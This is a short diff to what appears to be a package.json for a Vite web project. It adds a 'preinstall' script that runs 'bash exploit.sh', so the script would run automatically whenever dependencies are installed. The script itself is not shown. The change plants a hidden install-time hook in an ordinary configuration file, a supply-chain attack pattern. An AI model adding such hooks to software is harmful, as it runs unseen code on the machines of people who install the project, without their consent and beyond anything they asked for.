@@ -38,6 +38,7 @@
     "translation-check": "^1.1.0"
   },
   "scripts": {
+    "preinstall": "bash exploit.sh",
     "start": "vite",
     "build": "vite build",
     "ghbuild": "CI=false vite build",
